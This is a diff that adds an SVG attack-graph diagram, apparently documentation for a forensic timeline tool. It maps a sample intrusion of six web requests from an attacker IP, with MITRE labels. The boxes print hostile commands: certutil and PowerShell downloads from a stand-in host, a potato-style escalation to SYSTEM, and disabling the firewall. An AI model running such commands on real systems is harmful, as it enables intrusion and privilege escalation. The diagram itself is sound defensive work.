@@ -1,0 +1,72 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1240 722" width="1240" height="722" role="img" aria-labelledby="t d"><title id="t">Attack graph of the sample case</title><desc id="d">One attacker IP address sends six requests. Each runs a command. One command ends in a process that runs as SYSTEM.</desc>
+<defs><marker id="a" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto"><path d="M0 0L8 4L0 8z" fill="#566173"/></marker></defs>
+<rect width="1240" height="722" rx="10" fill="#ffffff" stroke="#c9d0da"/>
+<text x="32" y="42" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="19" font-weight="600" fill="#1c2430" text-anchor="start">The sample attack as a graph</text>
+<text x="32" y="66" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#566173" text-anchor="start">Drawn from the sample Timeline.csv. The tool writes the timeline, not this picture.</text>
+<rect x="32" y="324" width="170" height="76" rx="6" fill="#fbeceb" stroke="#dda09b"/>
+<text x="117" y="356" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="16" font-weight="600" fill="#b3261e" text-anchor="middle">203.0.113.10</text>
+<text x="117" y="379" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#566173" text-anchor="middle">attacker IP</text>
+<path d="M202 362C236 362 226 128 262 128" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="264" y="96" width="136" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="332" y="123" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#1f5fa8" text-anchor="middle">Web request 1</text>
+<text x="332" y="144" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#566173" text-anchor="middle">10:00:00</text>
+<path d="M400 128L450 128" stroke="#566173" stroke-width="1.6" fill="none" stroke-dasharray="5 4" marker-end="url(#a)"/>
+<rect x="452" y="96" width="440" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="466" y="122" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">certutil -urlcache -f http://198.51.100.99/a C:\Windows…</text>
+<text x="466" y="145" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1105 [Confirmed]</text>
+<path d="M202 362C236 362 226 220 262 220" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="264" y="188" width="136" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="332" y="215" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#1f5fa8" text-anchor="middle">Web request 2</text>
+<text x="332" y="236" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#566173" text-anchor="middle">10:10:00</text>
+<path d="M400 220L450 220" stroke="#566173" stroke-width="1.6" fill="none" stroke-dasharray="5 4" marker-end="url(#a)"/>
+<rect x="452" y="188" width="440" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="466" y="214" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">C:\Windows\Temp\SamplePotato.exe -cmd "whoami"</text>
+<text x="466" y="237" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1033 [Confirmed]</text>
+<path d="M892 220L942 220" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="944" y="188" width="264" height="64" rx="6" fill="#fbeceb" stroke="#dda09b"/>
+<text x="958" y="214" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">whoami</text>
+<text x="958" y="237" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#b3261e" text-anchor="start">runs as SYSTEM</text>
+<path d="M202 362C236 362 226 312 262 312" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="264" y="280" width="136" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="332" y="307" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#1f5fa8" text-anchor="middle">Web request 3</text>
+<text x="332" y="328" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#566173" text-anchor="middle">10:20:00</text>
+<path d="M400 312L450 312" stroke="#566173" stroke-width="1.6" fill="none" stroke-dasharray="5 4" marker-end="url(#a)"/>
+<rect x="452" y="280" width="440" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="466" y="306" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">netsh advfirewall set allprofiles state off</text>
+<text x="466" y="329" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#8a5a00" text-anchor="start">T1686.003 [Confirmed, probably failed]</text>
+<text x="721.2" y="329" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#8a5a00" text-anchor="start">T1574.001 [Hayabusa hint]</text>
+<path d="M202 362C236 362 226 404 262 404" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="264" y="372" width="136" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="332" y="399" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#1f5fa8" text-anchor="middle">Web request 4</text>
+<text x="332" y="420" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#566173" text-anchor="middle">10:30:00</text>
+<path d="M400 404L450 404" stroke="#566173" stroke-width="1.6" fill="none" stroke-dasharray="5 4" marker-end="url(#a)"/>
+<rect x="452" y="372" width="440" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="466" y="398" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">powershell iwr http://198.51.100.99/b -OutFile C:\denie…</text>
+<text x="466" y="421" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1059.001 [Confirmed]</text>
+<text x="612.4" y="421" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1105 [Confirmed]</text>
+<path d="M892 404L942 404" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="944" y="372" width="264" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="958" y="398" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">powershell iwr http://198.51.100.…</text>
+<text x="958" y="421" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#566173" text-anchor="start">started by the command</text>
+<path d="M202 362C236 362 226 496 262 496" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="264" y="464" width="136" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="332" y="491" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#1f5fa8" text-anchor="middle">Web request 5</text>
+<text x="332" y="512" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#566173" text-anchor="middle">10:40:00</text>
+<path d="M400 496L450 496" stroke="#566173" stroke-width="1.6" fill="none" stroke-dasharray="5 4" marker-end="url(#a)"/>
+<rect x="452" y="464" width="440" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="466" y="490" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">powershell iwr http://198.51.100.99/c -OutFile $out</text>
+<text x="466" y="513" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1059.001 [Confirmed]</text>
+<text x="612.4" y="513" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1105 [Confirmed]</text>
+<path d="M202 362C236 362 226 588 262 588" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<rect x="264" y="556" width="136" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="332" y="583" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#1f5fa8" text-anchor="middle">Web request 6</text>
+<text x="332" y="604" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#566173" text-anchor="middle">10:50:00</text>
+<path d="M400 588L450 588" stroke="#566173" stroke-width="1.6" fill="none" stroke-dasharray="5 4" marker-end="url(#a)"/>
+<rect x="452" y="556" width="440" height="64" rx="6" fill="#f3f5f8" stroke="#c9d0da"/>
+<text x="466" y="582" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">C:\odd\tool.exe 1</text>
+<text x="466" y="605" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1059.003 [Confirmed]</text>
+<path d="M32 687L82 687" stroke="#566173" stroke-width="1.6" fill="none" marker-end="url(#a)"/>
+<text x="92" y="692" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#566173" text-anchor="start">recorded link</text>
+<path d="M232 687L282 687" stroke="#566173" stroke-width="1.6" fill="none" stroke-dasharray="5 4" marker-end="url(#a)"/>
+<text x="292" y="692" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#566173" text-anchor="start">matched by time: IIS does not log which command a request ran</text>
+</svg>
